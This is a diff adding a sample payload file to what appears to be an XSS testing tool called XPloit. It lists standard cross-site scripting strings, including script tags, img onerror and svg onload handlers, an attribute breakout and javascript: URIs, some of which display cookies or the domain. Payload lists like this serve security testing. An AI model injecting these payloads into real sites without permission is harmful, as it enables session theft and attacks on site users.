@@ -1,0 +1,19 @@
+# XPloit Sample Payloads
+# Add your custom payloads here (one per line)
+
+# Basic XSS
+<script>alert('XSS')</script>
+<script>alert(document.domain)</script>
+
+# Image-based
+<img src=x onerror=alert('XSS')>
+<img src=x onerror=alert(document.cookie)>
+
+# SVG-based
+<svg/onload=alert('XSS')>
+<svg><script>alert('XSS')</script></svg>
+
+# Advanced
+"><script>alert('XSS')</script>
+javascript:alert('XSS')
+<iframe src=javascript:alert('XSS')>
